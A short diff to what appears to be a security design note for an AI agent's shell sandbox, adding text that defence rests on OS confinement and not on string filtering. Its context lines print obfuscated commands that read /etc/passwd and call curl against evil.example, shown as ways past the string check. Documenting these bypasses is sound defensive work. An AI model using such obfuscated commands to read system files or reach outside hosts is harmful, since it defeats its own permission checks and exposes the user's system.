@@ -510,7 +510,10 @@ straight past it: `d=$(printf "\057etc"); cat ${d}/passwd`,
 `p=$(printf "\057etc/passwd"); cat $p`, `x="\x2fetc"; cat ${x}/passwd` and
 `b=$(printf "\143url"); $b http://evil.example` all pass the string check.
 
-The boundary is the OS sandbox. `createHeadlessPermissionEngine` declares
+Defense against command substitution and shell escapes therefore relies on
+OS confinement (Linux namespaces, seccomp-BPF and the bubblewrap adapter, or
+macOS Seatbelt), not on string filtering. The boundary is the OS sandbox.
+`createHeadlessPermissionEngine` declares
 `shellSandbox: { mode: "strict", networkAllowed: false }`
 (`HEADLESS_SHELL_SANDBOX`), and `createToolExecutor` forces that policy for
 every call it runs — caller options and `DIRGHA_SANDBOX_*` can narrow the
